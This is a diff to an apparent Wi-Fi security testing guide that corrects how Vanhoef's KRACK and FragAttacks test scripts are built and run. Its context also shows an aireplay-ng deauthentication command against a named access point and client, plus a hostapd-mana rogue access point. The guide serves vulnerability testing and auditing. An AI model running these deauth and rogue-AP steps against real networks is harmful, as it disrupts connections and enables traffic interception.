@@ -43,7 +43,9 @@ The 4-way handshake's M3 retransmission causes the supplicant to reinstall the s
 # Vanhoef's official test scripts
 git clone https://github.com/vanhoefm/krackattacks-scripts
 cd krackattacks-scripts/krackattack
-sudo ./krack-test-client.py --interface wlan0
+# Set the interface in krackattack/hostapd.conf (the script has no --interface flag); first run
+# ./build.sh in krackattack/ and ../krackattack/disable-hwcrypto.sh, then reboot.
+sudo ./krack-test-client.py
 # Tests the supplicant on a connected client
 ```
 
@@ -64,8 +66,8 @@ FragAttacks abuse 802.11 fragmentation and aggregation to inject frames that mix
 
 ```bash
 git clone https://github.com/vanhoefm/fragattacks
-cd fragattacks
-sudo ./test-fragattacks.py wlan0 --interface wlan0
+cd fragattacks/research && ./build.sh && source venv/bin/activate
+sudo ./fragattack.py wlan0 ping I,E,E          # add --ap to test an AP; needs the patched drivers from the repo
 # Suite of ~12 tests covering each variant
 ```
 
@@ -98,7 +100,9 @@ sudo hostapd-mana /tmp/krack_test_ap.conf
 sudo aireplay-ng --deauth 5 -a <real-BSSID> -c <client-MAC> wlan0mon
 
 # Run test once associated
-sudo ./krack-test-client.py --interface wlan0
+# Set the interface in krackattack/hostapd.conf (the script has no --interface flag); first run
+# ./build.sh in krackattack/ and ../krackattack/disable-hwcrypto.sh, then reboot.
+sudo ./krack-test-client.py
 ```
 
 ## Detection
